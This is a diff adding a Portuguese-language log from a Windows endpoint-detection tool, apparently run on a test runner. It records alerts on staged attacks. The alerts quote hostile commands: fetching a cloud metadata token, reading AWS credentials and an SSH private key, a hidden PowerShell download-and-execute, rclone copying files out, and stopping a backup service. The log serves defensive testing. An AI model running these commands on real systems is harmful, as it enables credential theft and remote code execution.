@@ -1,0 +1,40 @@
+﻿2026-12-24 16:55:43 Instalando a proteção: módulo 0.14.0, Windows 10.0.20348.0, PowerShell 5.1.20348.6016.
+2026-12-24 16:55:46 Componente nativo compilado: C:\ProgramData\MaisDetect\nativo\MaisDetect.Nativo.15BF3C2DAAD7CC98.dll
+2026-12-24 16:55:47 Componente nativo pronto para a Sentinela.
+2026-12-24 16:55:49 Autoproteção: serviço de vigia ligado.
+2026-12-24 16:55:49 Proteção instalada para o cliente 'teste' (lista liberada: 10.99.0.0/24).
+2026-12-24 16:55:50 Sentinela v0.14.0 iniciada (modo nativo): 14 fontes ativas; pastas vigiadas: D:\, C:\Users.
+2026-12-24 16:56:06 Regra 33: leitura vigiada em C:\Users\runneradmin\.oci; C:\Users\runneradmin\.aws; C:\Users\runneradmin\.ssh.
+2026-12-24 16:56:17 ALERTA [Alerta] Mineracao - Possível mineração de criptomoeda: provjobd.exe567507560 (PID 3520) em C:\Users\RUNNER~1\AppData\Local\Temp\provjobd.exe567507560 - o arquivo tem marcas de minerador (xmrig, randomx, ethash); confira. Só alerta.
+2026-12-24 16:56:51 AVISO porta exposta: TCP/135 (RPC, risco Alto) processo svchost - Movimento lateral e exploits RPC
+2026-12-24 16:56:51 AVISO porta exposta: TCP/139 (NetBIOS-SSN, risco Alto) processo System - SMB legado
+2026-12-24 16:56:51 AVISO porta exposta: TCP/445 (SMB, risco Alto) processo System - Ransomware / EternalBlue / movimento lateral
+2026-12-24 16:56:51 AVISO porta exposta: TCP/3389 (RDP, risco Alto) processo svchost - Força bruta e ransomware
+2026-12-24 16:56:51 AVISO porta exposta: TCP/5985 (WinRM HTTP, risco Médio) processo System - Execução remota
+2026-12-24 16:56:51 AVISO porta exposta: TCP/5986 (WinRM HTTPS, risco Médio) processo System - Execução remota
+2026-12-24 16:56:51 AVISO porta exposta: UDP/137 (NetBIOS-NS, risco Médio) processo System - Vazamento de informação / spoofing
+2026-12-24 16:56:51 AVISO porta exposta: UDP/138 (NetBIOS-DGM, risco Médio) processo System - Vazamento de informação
+2026-12-24 16:56:51 AVISO porta exposta: UDP/3389 (RDP, risco Alto) processo svchost - Força bruta e ransomware
+2026-12-24 17:00:20 Teste das regras iniciado pelo painel.
+2026-12-24 17:00:23 Teste das regras: 1 = Pego; 2 = Pego; 3 = Pego; 11 = Pego; 12 = Pego; 18 = Pego; 19 = Pego; 32 = Pego; 33 = Pego; 39 = Pego.
+2026-12-24 17:00:24 ALERTA [Alerta] Regra - O programa powershell.EXE falou com o serviço de metadados da cloud, que entrega as credenciais desta máquina. Comando: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.EXE" -command ". 'D:\a\_temp\a4dcd3f9-8a41-48fd-aa00-3ab3ce993b05.ps1'"
+2026-12-24 17:00:50 ALERTA [Critico] Regra - O programa estranho.exe falou com o serviço de metadados da cloud, que entrega as credenciais desta máquina. Comando: "C:\Users\Public\md\estranho.exe" liga 169.254.169.254 80 25  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-24 17:00:51 ALERTA [Critico] Regra - Leitura das credenciais da máquina no serviço de metadados da cloud pelo powershell.exe (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -WindowStyle Hidden -Command "Start-Sleep 12; Invoke-RestMethod http://169.254.169.254/metadata/identity/oauth2/token *** @{Metadata='true'}"  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-24 17:00:51 ALERTA [Alerta] Regra - O cmd.exe leu um arquivo de chaves de acesso (cloud ou SSH) (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\system32\cmd.exe" /c "type %USERPROFILE%\.aws\credentials" Regra em Observar: nada foi bloqueado.
+2026-12-24 17:00:51 ALERTA [Alerta] Regra - O programa peca.exe abriu um arquivo de chaves de acesso (cloud ou SSH) (usuário runnervm4wwbs\runneradmin). Arquivo: C:\Users\runneradmin\.ssh\id_rsa. Programa: C:\md\peca.exe Regra em Observar: nada foi bloqueado.
+2026-12-24 17:00:53 ALERTA [Alerta] Regra - Comando para parar um agente de cloud ou de backup (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\system32\sc.exe" stop CobianTeste Regra em Observar: nada foi bloqueado.
+2026-12-24 17:00:53 ALERTA [Alerta] Regra - O servidor w3wp abriu o cmd.exe (usuário runnervm4wwbs\runneradmin). Comando: "cmd.exe" /c echo normal
+2026-12-24 17:00:54 ALERTA [Critico] Regra - O servidor w3wp abriu o cmd.exe (usuário runnervm4wwbs\runneradmin). Comando: "cmd.exe" /c whoami & ping -n 15 127.0.0.1 O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-24 17:00:54 ALERTA [Critico] Regra - O powershell.exe baixou e executou um programa da internet, escondido (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -w hidden -Command "Start-Sleep 12; iex (New-Object Net.WebClient).DownloadString('http://127.0.0.1:9/a.ps1')"  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-24 17:00:54 ALERTA [Alerta] Regra - Programa de envio de arquivos para fora: rclone.exe (usuário runnervm4wwbs\runneradmin). Comando: "C:\md\rclone.exe" dorme 15 copy C:\md remoto:pasta --transfers 4  Regra em Observar: nada foi bloqueado.
+2026-12-24 17:01:06 ALERTA [Alerta] Regra - O programa estranho.exe enviou 0,0 GB para a internet em até 1 hora. Enviou para 203.0.113.200. Programa: C:\Users\Public\md\estranho.exe (PID 3324). Se for backup ou cópia combinada, é normal. Regra em Observar: nada foi bloqueado.
+2026-12-24 17:01:06 ALERTA [Alerta] Regra - A porta 3389 (Área de Trabalho Remota) recebeu conexão direto da internet, de 1 endereço. Exemplos: 203.0.113.201. Libere essa porta só para a VPN ou para os IPs da equipe, nas regras de rede da cloud (Security List ou grupo de segurança). Regra em Observar: nada foi bloqueado.
+2026-12-24 17:01:06 ALERTA [Alerta] Regra - A porta 445 (compartilhamento de arquivos (SMB)) recebeu conexão direto da internet, de 1 endereço. Exemplos: 203.0.113.201. Libere essa porta só para a VPN ou para os IPs da equipe, nas regras de rede da cloud (Security List ou grupo de segurança). Regra em Observar: nada foi bloqueado.
+2026-12-24 17:01:07 ALERTA [Alerta] Mineracao - Possível mineração de criptomoeda: estranho.exe (PID 3324) em C:\Users\Public\md\estranho.exe - conexão a porta usada por pools de mineração (203.0.113.200:7777); confira o programa. Só alerta.
+2026-12-24 17:01:42 ALERTA [Critico] Regra - A máquina 10.99.0.2 foi bloqueada por 1 hora: errou a senha 10 vezes em 10 minutos na conta 'testemd', com que essa máquina nunca entrou aqui. Para liberar: aba Proteção, botão Desbloquear.
+2026-12-24 17:01:42 ALERTA [Critico] Regra - A máquina 10.99.0.2 entrou com a conta 'testemd' depois de 12 senhas erradas em sequência rápida, no ritmo de um programa. A conta 'testemd' pode estar comprometida: troque a senha dela e confira o que foi feito. Ela já tinha sido bloqueada.
+2026-12-24 17:01:43 ALERTA [Alerta] ForcaBruta - IP 203.0.113.200 bloqueado: 2 falhas de login em 3 s via Logon do Windows (4625) (usuários: testemd) - detectado em tempo real
+2026-12-24 17:01:43 ALERTA [Critico] Regra - O IP 203.0.113.200 entrou com a conta 'testemd' depois de 12 senhas erradas em sequência rápida, no ritmo de um programa. A conta 'testemd' pode estar comprometida: troque a senha dela e confira o que foi feito. O IP já estava bloqueado.
+2026-12-24 17:05:07 ALERTA [Alerta] Regra - O agente de cloud ou backup parou: serviço 'Cobian Backup de teste'. Estava rodando e está parado há 5 minutos. Regra em Observar: nada foi bloqueado.
+2026-12-24 17:06:31 ALERTA [Alerta] Regra - 3 máquinas pararam de responder à Central há mais de 3 minutos: SRV-A, SRV-B e SRV-OUTRA. Confira se foram desligadas ou se estão sem rede. Regra em Observar: nada foi bloqueado.
+2026-12-24 17:10:12 Proteção desinstalada (tarefas automáticas, listas de atacantes e arquivos-isca): 3 ações desfeitas, 0 erros.
